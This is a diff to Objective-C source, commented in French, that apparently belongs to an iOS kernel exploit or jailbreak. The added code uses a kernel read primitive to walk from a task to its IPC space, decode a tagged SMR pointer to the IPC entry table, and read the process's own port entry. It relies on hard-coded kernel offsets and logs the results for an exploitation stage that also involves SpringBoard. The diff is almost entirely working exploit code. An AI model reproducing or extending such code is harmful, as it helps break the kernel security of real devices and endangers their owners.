@@ -1725,6 +1725,22 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         if (v & kSign39) v |= ~kVA39;
         return v;
     };
+    // v147 : la table IPC est un pointeur ETIQUETE (SMR).  Mesure v146a :
+    // *(space+0x48) = 0xffffffde1ef1a019 -> les 5 bits bas sont une etiquette,
+    // pas une adresse.  Le moteur duo applique RCDecodeSMRPointer ; on reprend
+    // exactement sa regle (signe mis : on efface 0x1f ; signe absent : on
+    // efface 0x3fff et on force le signe).
+    uint64_t (^smr)(uint64_t) = ^uint64_t(uint64_t raw) {
+        uint64_t v = raw & kVA39;
+        if ((v & kSign39) == 0) {
+            if (!v) return 0;
+            v = (v & ~UINT64_C(0x3fff) & ~kSign39) | kSign39;
+        } else {
+            v &= ~UINT64_C(0x1f);
+        }
+        if (v & kSign39) v |= ~kVA39;
+        return v;
+    };
     BOOL (^safe)(uint64_t) = ^BOOL(uint64_t a) {
         return a != 0 && (a & 0xfffffc0000000000ULL) == 0xfffffc0000000000ULL;
     };
@@ -1869,8 +1885,30 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // S4 : la condition rawStorageCompatible du moteur duo
             // (duo_milestone.m:2856) : le port cache de NOTRE tache doit etre
             // egal au ie_object BRUT de notre entree mach_task_self().
+            // Ce bloc ne resout que le proc de SpringBoard : il faut donc
+            // resoudre notre propre entree IPC ici, en trois lectures.
             uint64_t selfTask = p + 0x768;
-            uint64_t selfCtlRaw = 0;
+            uint64_t selfSpace = 0, selfRawTable = 0, selfTable = 0;
+            uint64_t selfCtlRaw = 0, selfEntryRaw = 0;
+            if (safe(selfTask) &&
+                krw_kreadbuf(selfTask + 0x310, &selfSpace, sizeof(selfSpace)) ==
+                    KRWStatusOK) {
+                b1bOps++;
+                selfSpace = dec39(selfSpace);
+                if (safe(selfSpace) &&
+                    krw_kreadbuf(selfSpace + 0x48, &selfRawTable,
+                                 sizeof(selfRawTable)) == KRWStatusOK) {
+                    b1bOps++;
+                    selfTable = smr(selfRawTable);
+                    uint64_t selfName = (uint64_t)mach_task_self();
+                    uint64_t selfEntryAddr = selfTable + (selfName >> 8) * 0x18;
+                    if (safe(selfTable) && safe(selfEntryAddr) &&
+                        krw_kreadbuf(selfEntryAddr, &selfEntryRaw,
+                                     sizeof(selfEntryRaw)) == KRWStatusOK) {
+                        b1bOps++;
+                    }
+                }
+            }
             if (safe(selfTask + (uint64_t)ctlOffset) &&
                 krw_kreadbuf(selfTask + (uint64_t)ctlOffset, &selfCtlRaw,
                              sizeof(selfCtlRaw)) == KRWStatusOK) {
@@ -1878,8 +1916,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S4 selfTask=%#llx selfCtlRaw=%#llx selfEntryRaw=%#llx "
                     @"rawStorageCompatible=%d ops=%d",
-                    selfTask, selfCtlRaw, entry[0],
-                    (selfCtlRaw == entry[0]) ? 1 : 0, b1bOps]];
+                    selfTask, selfCtlRaw, selfEntryRaw,
+                    (selfCtlRaw == selfEntryRaw) ? 1 : 0, b1bOps]];
             } else {
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S4 selfCtlRaw illisible (selfTask=%#llx)", selfTask]];
